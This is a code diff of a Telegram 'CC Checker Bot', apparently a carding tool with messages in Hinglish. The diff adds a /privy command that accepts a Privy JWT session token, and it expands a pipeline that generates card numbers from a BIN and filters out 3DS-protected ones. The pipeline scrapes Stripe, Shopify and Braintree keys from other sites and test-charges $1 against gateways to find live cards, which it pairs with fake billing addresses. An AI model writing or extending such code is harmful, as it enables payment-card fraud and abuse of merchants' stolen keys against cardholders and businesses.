@@ -844,8 +1581,48 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     else:
         await update.callback_query.edit_message_text(text, parse_mode="Markdown", reply_markup=main_menu())
 
-# ─── Button Handler ───────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# /privy — set Privy session token
+# ═══════════════════════════════════════════════════════════════════
+async def cmd_privy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    global privy_token
+    if ctx.args:
+        tok = ctx.args[0].strip()
+        # Verify token
+        async with aiohttp.ClientSession() as sess:
+            result = await privy_get_user(sess, tok)
+        if result["status"] == 200:
+            privy_token = tok
+            user = result["body"]
+            linked = user.get("linked_accounts",[])
+            await update.message.reply_text(
+                f"✅ *Privy session set!*\n\n"
+                f"User ID: `{user.get('id','?')}`\n"
+                f"Linked accounts: `{len(linked)}`\n"
+                f"3DS lookup: *enabled*",
+                parse_mode="Markdown",
+            )
+        else:
+            await update.message.reply_text(
+                f"❌ Invalid token (status {result['status']})\n"
+                f"Usage: `/privy <JWT_TOKEN>`",
+                parse_mode="Markdown",
+            )
+    else:
+        user_state[update.effective_user.id] = "awaiting_privy_token"
+        await update.message.reply_text(
+            "🔑 *Privy Token Setup*\n\n"
+            "Apna Privy JWT token bhejo.\n"
+            "Format: `/privy eyJhbGc...`\n\n"
+            "Ya seedha token message karo.",
+            parse_mode="Markdown",
+        )
+
+# ═══════════════════════════════════════════════════════════════════
+# BUTTON HANDLER
+# ═══════════════════════════════════════════════════════════════════
 async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    global privy_token
     q   = update.callback_query
     uid = q.from_user.id
     await q.answer()
@@ -853,7 +1630,7 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if q.data == "menu_main":
         user_state.pop(uid, None)
         await q.edit_message_text(
-            "👾 *CC Checker Bot v3*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇",
+            "👾 *CC Checker Bot v5*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇",
             parse_mode="Markdown", reply_markup=main_menu(),
         )
 
@@ -862,7 +1639,9 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await q.edit_message_text(
             "🔍 *Check CC*\n\n`CC|MM|YY|CVV`\n\n"
             "✅ Luhn check\n✅ BIN info + VBV/3DS detection\n"
-            "✅ Stripe SK/PK + Shopify + Braintree\n✅ Fake billing address",
+            "✅ Stripe SK/PK + Chaos Auth + Shopify + Braintree\n"
+            "✅ Privy 3DS lookup (if session set)\n"
+            "✅ Fake billing address",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
@@ -871,15 +1650,14 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await q.edit_message_text(
             "📋 *Bulk Check* — har line ek card:\n\n"
             "`4111111111111111|12|26|123`\n`5500005555555559|11|27|456`\n\n"
-            "Max 50 cards. Result mein CHARGED / LIVE / 3DS / DEAD breakdown dega 👇",
+            "Max 50 cards.",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
     elif q.data == "menu_gen":
         user_state[uid] = "awaiting_gen"
         await q.edit_message_text(
-            "⚙️ *Generate BIN*\n\nBIN bhejo (min 6 digits):\n`414720`\n\n"
-            "1000 cards generate → Luhn filter → non-VBV filter → gateway check → file",
+            "⚙️ *Generate BIN*\n\nBIN bhejo (min 6 digits):\n`414720`",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
@@ -888,8 +1666,19 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await q.edit_message_text(
             "🤖 *Auto Mode*\n\nBIN bhejo — full pipeline:\n"
             "1️⃣ 1000 CCs generate\n2️⃣ Luhn check\n3️⃣ Non-VBV filter\n"
-            "4️⃣ Auto-scrape Stripe SK/PK + Shopify\n5️⃣ Charge check\n"
-            "6️⃣ File — CHARGED + LIVE separated",
+            "4️⃣ Auto-scrape all keys\n5️⃣ Chaos + Stripe + Shopify check\n"
+            "6️⃣ Privy 3DS lookup\n7️⃣ File — CHARGED + LIVE + 3DS separated",
+            parse_mode="Markdown", reply_markup=back_kb(),
+        )
+
+    elif q.data == "menu_privy":
+        user_state[uid] = "awaiting_privy_token"
+        status = "✅ Active" if privy_token else "❌ Not set"
+        await q.edit_message_text(
+            f"🔑 *Privy Session Setup*\n\n"
+            f"Status: {status}\n\n"
+            f"JWT token bhejo ya\n`/privy <token>` use karo.\n\n"
+            f"Token set hone ke baad 3DS lookup automatically enable ho jata hai.",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
@@ -898,13 +1687,12 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         prog_msg = await q.message.reply_text("🔑 Shuru...")
         result   = await scrape_all_gateways(SCRAPE_TARGETS_DEFAULT + SCRAPE_TARGETS_EXTRA, progress_msg=prog_msg)
         keys     = result["keys"]
-
         key_lines = []
         for gw_id in GATEWAY_KEY_PATTERNS:
             if gw_id in keys:
-                key_lines.append(f"✅ `{gw_id:<16}` → `{keys[gw_id][:25]}...`")
+                key_lines.append(f"✅ `{gw_id:<18}` → `{keys[gw_id][:22]}...`")
             else:
-                key_lines.append(f"❌ `{gw_id:<16}` → Not found")
+                key_lines.append(f"❌ `{gw_id:<18}` → Not found")
         await prog_msg.edit_text(
             f"🔑 *Scrape Result*\n\nSites: `{result['tried']}`\n\n" + "\n".join(key_lines),
             parse_mode="Markdown", reply_markup=main_menu(),
@@ -918,21 +1706,57 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             "⚙️ *Generate* — BIN se 1000 CCs, filtered + file\n"
             "🤖 *Auto* — full pipeline, file with tiers\n"
             "🔄 *Scrape* — manually refresh all gateway keys\n"
+            "🔑 *Privy* — set Privy session for 3DS lookup\n"
             "━━━━━━━━━━━━━━━━━━━━━\n"
-            "**Result tiers:**\n"
-            "💚 `CHARGED`      — $1 auth passed\n"
-            "✅ `LIVE`         — tokenized OK\n"
-            "🔵 `REQUIRES_3DS` — 3DS triggered\n"
-            "❌ `DEAD`         — invalid/expired\n"
-            "⚠️ `UNKNOWN`      — ambiguous",
+            "**Gateways:**\n"
+            "`Stripe SK`  — $1 auth-only charge\n"
+            "`Stripe PK`  — tokenize + 3DS flag\n"
+            "`Chaos Auth` — Checkout.com auth\n"
+            "`Shopify`    — vault + checkout\n"
+            "`Braintree`  — tokenize + 3DS enrolled\n"
+            "`Privy`      — session-based 3DS lookup\n"
+            "━━━━━━━━━━━━━━━━━━━━━\n"
+            "**3DS Flows Detected:**\n"
+            "`3DS2 SDK`       — fingerprint/challenge\n"
+            "`3DS1 Redirect`  — legacy ACS redirect\n"
+            "`Issuer 3DS`     — decline_code auth_required\n"
+            "`PM flag`        — card.three_d_secure_usage\n"
+            "`Radar rule`     — Stripe Radar triggered\n"
+            "`Adyen 3DS`      — RedirectShopper/Challenge\n"
+            "`CKO 3DS`        — _links.redirect Pending",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
-# ─── Message Router ───────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# MESSAGE ROUTER
+# ═══════════════════════════════════════════════════════════════════
 async def message_router(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    global privy_token
     uid   = update.effective_user.id
     text  = update.message.text.strip()
     state = user_state.get(uid)
+
+    if state == "awaiting_privy_token":
+        # treat message as token
+        user_state.pop(uid, None)
+        tok = text.split()[-1]  # accept "Bearer xxx" or just "xxx"
+        async with aiohttp.ClientSession() as sess:
+            result = await privy_get_user(sess, tok)
+        if result["status"] == 200:
+            privy_token = tok
+            user = result["body"]
+            await update.message.reply_text(
+                f"✅ *Privy session set!*\n"
+                f"User: `{user.get('id','?')}`\n"
+                f"3DS lookup enabled.",
+                parse_mode="Markdown", reply_markup=main_menu(),
+            )
+        else:
+            await update.message.reply_text(
+                f"❌ Token invalid (status {result['status']})",
+                reply_markup=main_menu(),
+            )
+        return
 
     if state == "awaiting_chk":
         user_state.pop(uid, None)
@@ -952,7 +1776,9 @@ async def message_router(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         else:
             await update.message.reply_text("❓ /start bhejo.", reply_markup=main_menu())
 
-# ─── Check Single CC ──────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# CHECK SINGLE CC
+# ═══════════════════════════════════════════════════════════════════
 async def do_check(update: Update, text: str):
     parsed = parse_cc_input(text)
     if not parsed:
@@ -960,7 +1786,6 @@ async def do_check(update: Update, text: str):
         return
 
     msg = await update.message.reply_text("🔍 Checking...", parse_mode="Markdown")
-
     luhn     = luhn_check(parsed["card"])
     bin_data = await bin_lookup(parsed["card"])
 
@@ -968,50 +1793,51 @@ async def do_check(update: Update, text: str):
         await msg.edit_text("🔑 Gateway keys dhundh raha hun...", parse_mode="Markdown")
         await scrape_all_gateways(SCRAPE_TARGETS_DEFAULT)
 
-    await msg.edit_text("🌐 Gateway checks (Stripe SK+PK / Shopify / Braintree)...", parse_mode="Markdown")
+    await msg.edit_text(
+        "🌐 Checking: Stripe SK+PK | Chaos Auth | Shopify | Braintree"
+        + (" | Privy 3DS" if privy_token else ""),
+        parse_mode="Markdown",
+    )
     gw_result = await run_all_gateways(parsed)
 
     country_code = bin_data.get("country",{}).get("alpha2","US")
-    addr = fake_address(country_code)
-
-    result = build_result(parsed, luhn, bin_data, gw_result=gw_result, addr=addr)
+    addr         = fake_address(country_code)
+    result       = build_result(parsed, luhn, bin_data, gw_result=gw_result, addr=addr)
     await msg.edit_text(result, parse_mode="Markdown", reply_markup=main_menu())
 
-# ─── Bulk Check ───────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# BULK CHECK
+# ═══════════════════════════════════════════════════════════════════
 async def do_bulk_check(update: Update, text: str):
     cards = parse_bulk_cc_input(text)
     if not cards:
-        await update.message.reply_text("❌ No valid cards. Format: `CC|MM|YY|CVV`", parse_mode="Markdown")
+        await update.message.reply_text("❌ No valid cards.", parse_mode="Markdown")
         return
     if len(cards) > 50:
         await update.message.reply_text(f"⚠️ Max 50 — checking first 50 of {len(cards)}", parse_mode="Markdown")
         cards = cards[:50]
 
     header_msg = await update.message.reply_text(
-        f"📋 *Bulk Check* — `{len(cards)}` cards\nPreparing...",
-        parse_mode="Markdown",
+        f"📋 *Bulk Check* — `{len(cards)}` cards\nPreparing...", parse_mode="Markdown",
     )
 
     if not any(v for v in cached_keys.values() if v):
         await header_msg.edit_text(
-            f"📋 *Bulk Check* — `{len(cards)}` cards\n🔑 Scraping gateway keys...",
-            parse_mode="Markdown",
+            f"📋 *Bulk Check* — `{len(cards)}` cards\n🔑 Scraping gateway keys...", parse_mode="Markdown",
         )
         await scrape_all_gateways(SCRAPE_TARGETS_DEFAULT)
 
     await header_msg.edit_text(
-        f"📋 *Bulk Check* — `{len(cards)}` cards\nProcessing... 👇",
-        parse_mode="Markdown",
+        f"📋 *Bulk Check* — `{len(cards)}` cards\nProcessing... 👇", parse_mode="Markdown",
     )
 
-    tiers = {"CHARGED": [], "LIVE": [], "REQUIRES_3DS": [], "DEAD": [], "UNKNOWN": []}
+    tiers = {"CHARGED":[],"LIVE":[],"REQUIRES_3DS":[],"DEAD":[],"UNKNOWN":[]}
 
     for idx, parsed in enumerate(cards, 1):
         luhn      = luhn_check(parsed["card"])
         bin_data  = await bin_lookup(parsed["card"])
         gw_result = await run_all_gateways(parsed)
-
-        tier = gw_result["best_tier"]
+        tier      = gw_result["best_tier"]
         tiers.get(tier, tiers["UNKNOWN"]).append(parsed["card"])
 
         country_code = bin_data.get("country",{}).get("alpha2","US")
@@ -1025,18 +1851,16 @@ async def do_bulk_check(update: Update, text: str):
         if idx < len(cards):
             await asyncio.sleep(0.5)
 
-    # summary
     summary_lines = ["📊 *Bulk Summary*\n"]
     for tier_name, icon in [("CHARGED","💚"),("LIVE","✅"),("REQUIRES_3DS","🔵"),("DEAD","❌"),("UNKNOWN","⚠️")]:
         count = len(tiers[tier_name])
         summary_lines.append(f"{icon} `{tier_name:<14}` → `{count}`")
     summary_lines.append(f"\n**Total:** `{len(cards)}`")
+    await update.message.reply_text("\n".join(summary_lines), parse_mode="Markdown", reply_markup=main_menu())
 
-    await update.message.reply_text(
-        "\n".join(summary_lines), parse_mode="Markdown", reply_markup=main_menu()
-    )
-
-# ─── Generate + Full Pipeline ─────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# GENERATE + FULL PIPELINE
+# ═══════════════════════════════════════════════════════════════════
 async def do_gen(update: Update, raw_bin: str):
     if not raw_bin.isdigit() or len(raw_bin) < 6:
         await update.message.reply_text("❌ BIN min 6 digits ka hona chahiye.")
@@ -1050,7 +1874,7 @@ async def do_gen(update: Update, raw_bin: str):
     await msg.edit_text("2️⃣ Luhn check...", parse_mode="Markdown")
     luhn_valid = [c for c in batch if luhn_check(c["card"])]
 
-    await msg.edit_text("3️⃣ BIN lookup + VBV/3DS filter...", parse_mode="Markdown")
+    await msg.edit_text("3️⃣ BIN lookup + VBV filter...", parse_mode="Markdown")
     bin_data   = await bin_lookup(raw_bin)
     vbv_status = check_vbv(raw_bin + "0"*10, bin_data)
 
@@ -1063,26 +1887,25 @@ async def do_gen(update: Update, raw_bin: str):
 
     if vbv_status == "vbv":
         await msg.edit_text(
-            f"🔴 BIN `{raw_bin}` VBV/3DS hai.\n"
-            f"Non-VBV BIN use karo — pipeline stopped.",
+            f"🔴 BIN `{raw_bin}` VBV/3DS hai.\nNon-VBV BIN use karo — pipeline stopped.",
             parse_mode="Markdown", reply_markup=main_menu(),
         )
         return
 
     non_vbv = luhn_valid
 
-    # Step 4 — scrape keys
-    await msg.edit_text("4️⃣ Gateway keys scraping (Stripe SK/PK + Shopify)...", parse_mode="Markdown")
+    await msg.edit_text("4️⃣ Gateway keys scraping (all)...", parse_mode="Markdown")
     if not any(v for v in cached_keys.values() if v):
-        await scrape_all_gateways(SCRAPE_TARGETS_DEFAULT, progress_msg=msg)
+        await scrape_all_gateways(SCRAPE_TARGETS_DEFAULT + SCRAPE_TARGETS_EXTRA, progress_msg=msg)
 
     keys_found = [gw for gw, v in cached_keys.items() if v]
+    if privy_token:
+        keys_found.append("privy")
     key_status = f"✅ `{'`, `'.join(keys_found)}`" if keys_found else "❌ Nahi mili"
 
-    # Step 5 — gateway check
-    charged_cards   = []
-    live_cards      = []
-    three_ds_cards  = []
+    charged_cards  = []
+    live_cards     = []
+    three_ds_cards = []
 
     await msg.edit_text(
         f"5️⃣ Gateway checking `{len(non_vbv)}` cards...\n"
@@ -1094,7 +1917,7 @@ async def do_gen(update: Update, raw_bin: str):
 
     async def check_one(card: dict):
         async with semaphore:
-            gw = await run_all_gateways(card)
+            gw   = await run_all_gateways(card)
             tier = gw["best_tier"]
             if tier == "CHARGED":
                 charged_cards.append({**card, "gw_text": gw["text"]})
@@ -1118,7 +1941,6 @@ async def do_gen(update: Update, raw_bin: str):
         except Exception:
             pass
 
-    # Build output file — 3 sections
     def _card_line(c: dict) -> str:
         addr = fake_address(country_code)
         return (
@@ -1182,7 +2004,9 @@ async def do_gen(update: Update, raw_bin: str):
         ),
     )
 
-# ─── Commands ─────────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# COMMANDS
+# ═══════════════════════════════════════════════════════════════════
 async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     text = " ".join(ctx.args).strip() if ctx.args else ""
     if text:
@@ -1215,18 +2039,21 @@ async def cmd_auto(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         user_state[update.effective_user.id] = "awaiting_auto"
         await update.message.reply_text("🤖 BIN bhejo:", reply_markup=back_kb())
 
-# ─── Main ─────────────────────────────────────────────────────────
+# ═══════════════════════════════════════════════════════════════════
+# MAIN
+# ═══════════════════════════════════════════════════════════════════
 def main():
     app = ApplicationBuilder().token(BOT_TOKEN).build()
-    app.add_handler(CommandHandler("start", start))
-    app.add_handler(CommandHandler("help",  start))
-    app.add_handler(CommandHandler("chk",   cmd_chk))
-    app.add_handler(CommandHandler("bulk",  cmd_bulk))
-    app.add_handler(CommandHandler("gen",   cmd_gen))
-    app.add_handler(CommandHandler("auto",  cmd_auto))
+    app.add_handler(CommandHandler("start",  start))
+    app.add_handler(CommandHandler("help",   start))
+    app.add_handler(CommandHandler("chk",    cmd_chk))
+    app.add_handler(CommandHandler("bulk",   cmd_bulk))
+    app.add_handler(CommandHandler("gen",    cmd_gen))
+    app.add_handler(CommandHandler("auto",   cmd_auto))
+    app.add_handler(CommandHandler("privy",  cmd_privy))
     app.add_handler(CallbackQueryHandler(button_handler))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, message_router))
-    print("Bot running — v3")
+    print("Bot running — v5 | 3DS hardened | Chaos Auth | Shopify vault | Privy session")
     app.run_polling()
 
 if __name__ == "__main__":
